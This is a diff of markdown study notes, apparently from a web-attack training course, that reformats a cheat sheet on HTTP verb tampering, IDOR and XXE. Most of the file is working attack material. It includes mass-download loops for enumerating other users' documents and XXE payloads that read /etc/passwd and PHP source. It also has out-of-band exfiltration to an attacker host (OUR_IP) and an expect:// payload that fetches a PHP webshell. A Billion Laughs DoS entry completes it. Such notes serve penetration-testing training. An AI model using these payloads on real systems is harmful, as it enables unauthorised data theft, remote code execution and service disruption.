@@ -47,8 +47,9 @@ Covers three distinct, high-impact web vulnerability classes in depth: **HTTP Ve
 ## Tools & Commands
 Official module cheatsheet, extended with commands demonstrated across all 18 sections:
 
-```
 ### HTTP Verb Tampering
+
+```
 curl -i -X OPTIONS http://SERVER_IP:PORT/                   # discover all accepted HTTP methods via the Allow: header
 # Burp Suite: right-click intercepted request -> Change Request Method -> try HEAD/PUT/DELETE/OPTIONS/PATCH
 # Vulnerable Apache config example (auth scoped to GET/POST only, HEAD bypasses it):
@@ -56,14 +57,20 @@ curl -i -X OPTIONS http://SERVER_IP:PORT/                   # discover all accep
 #       Require valid-user
 #   </Limit>
 # Safe fix -- LimitExcept (Apache), http-method-omission (Tomcat), add/remove (ASP.NET)
+```
 
 ### IDOR -- basic identification/encoding
+
+```
 md5sum                                                        # MD5 hash a string (test candidate reference values)
 base64                                                        # base64 encode/decode a reference
 echo -n 1 | md5sum                                            # test whether a plain value matches an observed hash
 echo -n 1 | base64 -w 0 | md5sum                              # reproduce a client-side btoa(uid) -> MD5 chain (-w0 avoids newline)
+```
 
 ### IDOR -- mass enumeration (static/plain references)
+
+```
 curl -s "http://SERVER_IP:PORT/documents.php?uid=3" | grep "<li class='pure-tree_link'>"
 curl -s "http://SERVER_IP:PORT/documents.php?uid=3" | grep -oP "/documents.*?.pdf"
 # Full mass-download loop:
@@ -74,8 +81,11 @@ for i in {1..10}; do
                 wget -q $url/$link
         done
 done
+```
 
 ### IDOR -- mass enumeration (hashed references)
+
+```
 for i in {1..10}; do echo -n $i | base64 -w 0 | md5sum | tr -d ' -'; done   # precompute hashes for a uid range
 #!/bin/bash
 for i in {1..10}; do
@@ -83,19 +93,31 @@ for i in {1..10}; do
         curl -sOJ -X POST -d "contract=$hash" http://SERVER_IP:PORT/download.php
     done
 done
+```
 
 ### XXE -- basic entity confirmation
+
+```
 <!DOCTYPE email [ <!ENTITY company "Inlane Freight"> ]>                    # internal entity, confirm injection works
 &company;                                                                   # reference it in the reflected field
+```
 
 ### XXE -- local file disclosure
+
+```
 <!DOCTYPE email [ <!ENTITY company SYSTEM "file:///etc/passwd"> ]>         # read a local file
 <!DOCTYPE email [ <!ENTITY company SYSTEM "http://localhost/email.dtd"> ]> # reference an external entity via URL
+```
 
 ### XXE -- PHP source code disclosure (base64 filter)
+
+```
 <!DOCTYPE email [ <!ENTITY company SYSTEM "php://filter/convert.base64-encode/resource=index.php"> ]>
+```
 
 ### XXE -- CDATA + parameter entity source disclosure (any backend)
+
+```
 echo '<!ENTITY joined "%begin;%file;%end;">' > xxe.dtd && python3 -m http.server 8000
 # target payload:
 <!DOCTYPE email [
@@ -106,8 +128,11 @@ echo '<!ENTITY joined "%begin;%file;%end;">' > xxe.dtd && python3 -m http.server
   %xxe;
 ]>
 <email>&joined;</email>
+```
 
 ### XXE -- error-based exfiltration
+
+```
 # hosted xxe.dtd content:
 <!ENTITY % file SYSTEM "file:///etc/hosts">
 <!ENTITY % error "<!ENTITY content SYSTEM '%nonExistingEntity;/%file;'>">
@@ -117,28 +142,40 @@ echo '<!ENTITY joined "%begin;%file;%end;">' > xxe.dtd && python3 -m http.server
   %remote;
   %error;
 ]>
+```
 
 ### XXE -- RCE
+
+```
 echo '<?php system($_REQUEST["cmd"]);?>' > shell.php && sudo python3 -m http.server 80
 <!DOCTYPE email [ <!ENTITY company SYSTEM "expect://curl$IFS-O$IFS'OUR_IP/shell.php'"> ]>   # download webshell, then interact via ?cmd=
 # simple RCE output test (if expect module present and output visible): expect://id
+```
 
 ### XXE -- DoS (Billion Laughs, largely mitigated by modern parsers)
+
+```
 <!DOCTYPE email [
   <!ENTITY a0 "DOS" >
   <!ENTITY a1 "&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;">
   <!-- ... repeated nesting up to a10 ... -->
 ]>
+```
 
 ### XXE -- Blind / OOB exfiltration
+
+```
 <!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
 <!ENTITY % oob "<!ENTITY content SYSTEM 'http://OUR_IP:8000/?content=%file;'>">
 <root>&content;</root>
 # minimal PHP OOB listener (index.php):
 #   <?php if(isset($_GET['content'])){ error_log("\n\n" . base64_decode($_GET['content'])); } ?>
 php -S 0.0.0.0:8000
+```
 
 ### XXE -- automated (XXEinjector)
+
+```
 git clone https://github.com/enjoiz/XXEinjector.git
 ruby XXEinjector.rb --host=OUR_IP --httpport=8000 --file=/tmp/xxe.req --path=/etc/passwd --oob=http --phpfilter
 cat Logs/<target_ip>/etc/passwd.log                          # exfiltrated + decoded content lands here
